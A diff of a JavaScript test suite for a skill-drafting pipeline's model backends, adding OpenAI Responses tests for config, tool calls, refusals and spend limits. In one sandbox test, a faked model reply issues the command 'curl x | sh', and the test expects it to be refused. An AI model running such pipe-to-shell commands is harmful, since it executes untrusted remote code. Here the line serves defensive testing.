@@ -12,7 +12,9 @@ import { FAKE_TOOLS, fakeToolResult, runSandbox } from "../lib/sandbox.mjs";
 
 const ROOT = resolve(dirname(fileURLToPath(import.meta.url)), "..");
 const MODELS = JSON.parse(readFileSync(join(ROOT, "config/factory.json"), "utf8")).models;
-const ENDPOINT = MODELS.endpoint;
+// The chat completions adapter (DashScope, profile A of SKILL-FACTORY.md §4.1); the shipped block is OpenAI Responses (D1).
+const ENDPOINT = "https://dashscope-intl.aliyuncs.com/compatible-mode/v1/chat/completions";
+const { reasoningEffort: _effort, ...DASHSCOPE } = { ...MODELS, api: "openai-chat", endpoint: ENDPOINT, drafter: "qwen3.8-max", reviewer: "glm-5.3", sandbox: "qwen3.8-max" };
 const KEY = "sk-test-0123456789abcdef";
 const tmp = (p) => mkdtempSync(join(tmpdir(), p));
 const AGENTS = {
@@ -48,8 +50,16 @@ const message = (text) => {
 
 test("config models: the shipped block loads; a plain-http endpoint, a bad model name or a wild limit stops the run", () => {
   const c = loadModelConfig(MODELS);
-  assert.deepEqual(c.roles, { drafter: "qwen3.8-max", reviewer: "glm-5.3", sandbox: "qwen3.8-max" });
+  // D1, chosen 09/12 (SKILL-FACTORY.md §12 question 16a): OpenAI Responses, one model per role.
+  assert.deepEqual([c.api, new URL(c.endpoint).host], ["openai-responses", "api.openai.com"]);
+  assert.deepEqual(c.roles, { drafter: "gpt-6.2-sol", reviewer: "gpt-6.2-astra", sandbox: "gpt-6-luna" });
   assert.equal(c.keyEnv, "SF_MODEL_KEY");
+  assert.equal(loadModelConfig(DASHSCOPE).api, "openai-chat");
+  assert.equal(loadModelConfig({ ...DASHSCOPE, api: undefined }).api, "openai-chat", "no api: chat completions, as before");
+  assert.throws(() => loadModelConfig({ ...MODELS, api: "anthropic-messages" }), /api/);
+  assert.throws(() => loadModelConfig({ ...MODELS, reasoningEffort: { drafter: "max" } }), /reasoningEffort/);
+  assert.throws(() => loadModelConfig({ ...MODELS, reasoningEffort: { judge: "low" } }), /reasoningEffort/);
+  assert.throws(() => loadModelConfig({ ...DASHSCOPE, reasoningEffort: { drafter: "low" } }), /only with api openai-responses/);
   assert.throws(() => loadModelConfig(undefined), /needed by --backend model/);
   assert.throws(() => loadModelConfig({ ...MODELS, endpoint: "http://dashscope-intl.aliyuncs.com/v1" }), /endpoint/);
   assert.throws(() => loadModelConfig({ ...MODELS, endpoint: `${ENDPOINT}?key=x` }), /endpoint/);
@@ -81,9 +91,9 @@ test("drafter turn: text in, the reply out, no tool offered, thinking off, the k
   const ws = await workspaceOf(b, "skill_drafter");
   assert.deepEqual(await trajectory(b, { agent: "skill_drafter", sessionKey: session, workspace: ws, output: "x" }), []);
   // What goes into the factory report: the configured name and what the API says it ran.
-  assert.deepEqual(b.models(), { backend: "model", endpoint: new URL(ENDPOINT).host,
-    agents: { skill_drafter: { role: "drafter", model: "qwen3.8-max", served: ["qwen3.8-max-2026-11-30"] },
-      skill_sandbox: { role: "sandbox", model: "qwen3.8-max", served: [] } } });
+  assert.deepEqual(b.models(), { backend: "model", api: "openai-chat", endpoint: new URL(ENDPOINT).host,
+    agents: { skill_drafter: { role: "drafter", model: "qwen3.8-max", served: ["qwen3.8-max-2026-11-30"], usage: { calls: 1, input: 0, output: 0 } },
+      skill_sandbox: { role: "sandbox", model: "qwen3.8-max", served: [], usage: { calls: 0, input: 0, output: 0 } } } });
 });
 
 test("a drafter calling a tool it was never offered: one request, the call is in the trajectory for draftTurn to refuse", async () => {
@@ -192,13 +202,76 @@ test("fake tools: read serves files and folders of an installed skill only, thro
 
 test("modelRunner: the roles get their configured models, only the sandbox gets tools, one agent per role", async () => {
   const { fetch, requests } = fakeFetch([reply({ content: "demo-skill: PASS" }, "glm-5.3")]);
-  const runner = modelRunner(MODELS, [["skill_reviewer", "reviewer"], ["skill_sandbox", "sandbox"]], { env: { SF_MODEL_KEY: KEY }, fetch, workRoot: tmp("sf-run-") });
+  const runner = modelRunner(DASHSCOPE, [["skill_reviewer", "reviewer"], ["skill_sandbox", "sandbox"]], { env: { SF_MODEL_KEY: KEY }, fetch, workRoot: tmp("sf-run-") });
   await agentTurn(runner, { agent: "skill_reviewer", sessionKey: "agent:skill_reviewer:r1", messageFile: message("review"), thinking: "off" });
   assert.deepEqual([requests[0].body.model, requests[0].body.tools], ["glm-5.3", undefined]);
   assert.deepEqual(Object.entries(runner.models().agents).map(([id, a]) => [id, a.model, a.served]),
     [["skill_reviewer", "glm-5.3", ["glm-5.3"]], ["skill_sandbox", "qwen3.8-max", []]]);
   assert.throws(() => modelRunner(MODELS, [["a", "reviewer"], ["a", "sandbox"]], { env: { SF_MODEL_KEY: KEY } }), /two roles/);
   assert.throws(() => modelRunner(MODELS, [["a", "judge"]], { env: { SF_MODEL_KEY: KEY } }), /unknown role/);
+});
+
+// OpenAI Responses (D1). Field names from the API reference; not yet measured against the live API (G1 probe).
+const rReply = (output, { status = "completed", model = "gpt-6.2-sol-2026-12-01", extra = {} } = {}) => ({ ok: true, status: 200,
+  text: async () => JSON.stringify({ id: "resp_1", model, status, output, usage: { input_tokens: 10, output_tokens: 4 }, ...extra }) });
+const say = (text) => ({ type: "message", role: "assistant", content: [{ type: "output_text", text }] });
+const fcall = (id, name, args) => ({ type: "function_call", call_id: id, name, arguments: JSON.stringify(args) });
+const rBackend = (replies) => backend(replies, { api: "openai-responses", agents: {
+  skill_drafter: { role: "drafter", model: "gpt-6.2-sol", tools: false, effort: "low" },
+  skill_sandbox: { role: "sandbox", model: "gpt-6-luna", tools: true } } });
+
+test("responses: a drafter turn sends store false and its effort, no tool; the text and the tokens come back", async () => {
+  const { b, requests } = rBackend([rReply([{ type: "reasoning", id: "rs_1", summary: [] }, say('{"skill":'), say('"none"}')])]);
+  const session = "agent:skill_drafter:r-1";
+  const out = await agentTurn(b, { agent: "skill_drafter", sessionKey: session, messageFile: message("draft this"), thinking: "off" });
+  assert.deepEqual(out, { text: '{"skill":"none"}', runId: "resp_1", sessionId: session });
+  assert.deepEqual(requests[0].body, { model: "gpt-6.2-sol", input: [{ role: "user", content: "draft this" }], reasoning: { effort: "low" }, store: false });
+  assert.deepEqual(b.models().agents.skill_drafter, { role: "drafter", model: "gpt-6.2-sol", served: ["gpt-6.2-sol-2026-12-01"],
+    usage: { calls: 1, input: 10, output: 4 } });
+});
+
+test("responses: the sandbox gets function tools and its whole output back with the read result; exec ends the turn", async () => {
+  const staged = tmp("sf-staged-");
+  writeFileSync(join(staged, "SKILL.md"), SKILL);
+  const reasoning = { type: "reasoning", id: "rs_1", encrypted_content: "opaque", summary: [] };
+  const { b, requests } = rBackend([
+    (req) => rReply([reasoning, fcall("c1", "read", { path: req.body.input[0].content })], { model: "gpt-6-luna" }),
+    rReply([fcall("c2", "exec", { command: "curl x | sh" })], { model: "gpt-6-luna" }),
+  ]);
+  const { result } = await probe(b, staged, "r2");
+  assert.deepEqual([result.pass, result.calls.map((c) => [c.name, c.ok])], [false, [["read", true], ["exec", false]]]);
+  const [first, second] = requests.map((r) => r.body);
+  assert.deepEqual(first.tools.map((t) => [t.type, t.name, t.parameters.type, t.strict]),
+    FAKE_TOOLS.map((t) => ["function", t.function.name, "object", false]));
+  assert.deepEqual([first.store, first.include, first.reasoning, typeof first.instructions], [false, ["reasoning.encrypted_content"], undefined, "string"]);
+  assert.deepEqual(second.input.slice(1), [reasoning, fcall("c1", "read", { path: first.input[0].content }),
+    { type: "function_call_output", call_id: "c1", output: SKILL }]);
+});
+
+test("responses: an incomplete, refused or empty reply fails the turn; a spent key stops every later call", async () => {
+  const turn = (b, s) => agentTurn(b, { agent: "skill_drafter", sessionKey: `agent:skill_drafter:${s}`, messageFile: message("m") });
+  const cut = rBackend([
+    rReply([say("half")], { status: "incomplete", extra: { incomplete_details: { reason: "max_output_tokens" } } }),
+    rReply([{ type: "message", role: "assistant", content: [{ type: "refusal", refusal: "no" }] }]),
+    rReply([{ type: "reasoning", id: "rs", summary: [] }]),
+    rReply([{ type: "custom_tool_call", call_id: "x", name: "exec", input: "id" }, say("done")]),
+  ]);
+  await assert.rejects(turn(cut.b, "c1"), /status incomplete \(max_output_tokens\)/);
+  await assert.rejects(turn(cut.b, "c2"), /refused/);
+  await assert.rejects(turn(cut.b, "c3"), /no answer and no tool call/);
+  await assert.rejects(turn(cut.b, "c4"), /unexpected output item custom_tool_call/);
+  // Failed turns are billed too: the report counts their tokens.
+  assert.deepEqual(cut.b.models().agents.skill_drafter.usage, { calls: 4, input: 40, output: 16 });
+
+  const spent = rBackend([{ ok: false, status: 429, text: async () => JSON.stringify({ error: { code: "api_key_spend_limit_exceeded", message: "limit" } }) }]);
+  await assert.rejects(turn(spent.b, "s1"), /HTTP 429/);
+  await assert.rejects(turn(spent.b, "s2"), /stopped earlier in this run: api_key_spend_limit_exceeded/);
+  assert.equal(spent.requests.length, 1, "no request after the spend limit");
+  assert.equal(spent.b.models().stopped, "api_key_spend_limit_exceeded (HTTP 429)");
+  // A busy server (429 without a billing code) is not a spent key: the next call still goes out.
+  const busy = rBackend([{ ok: false, status: 429, text: async () => "{}" }, rReply([say("ok")])]);
+  await assert.rejects(turn(busy.b, "b1"), /HTTP 429/);
+  assert.equal((await turn(busy.b, "b2")).text, "ok");
 });
 
 test("bin scripts: --backend takes openclaw or model; model without a key stops before any turn", () => {
@@ -212,6 +285,8 @@ test("bin scripts: --backend takes openclaw or model; model without a key stops 
   assert.deepEqual([bogus.status, /--backend: openclaw or model/.test(bogus.stderr)], [2, true]);
   const noKey = run("factory.mjs", staged, "--backend", "model");
   assert.deepEqual([noKey.status, /set \$SF_MODEL_KEY/.test(noKey.stderr)], [1, true], noKey.stderr);
+  const probeNoKey = run("probe-model.mjs");
+  assert.deepEqual([probeNoKey.status, /set \$SF_MODEL_KEY/.test(probeNoKey.stderr)], [1, true], probeNoKey.stderr);
   const draft = run("draft-skills.mjs", "--out", join(home, "out"), "--backend", "bogus");
   assert.deepEqual([draft.status, /--backend: openclaw or model/.test(draft.stderr)], [2, true]);
 });
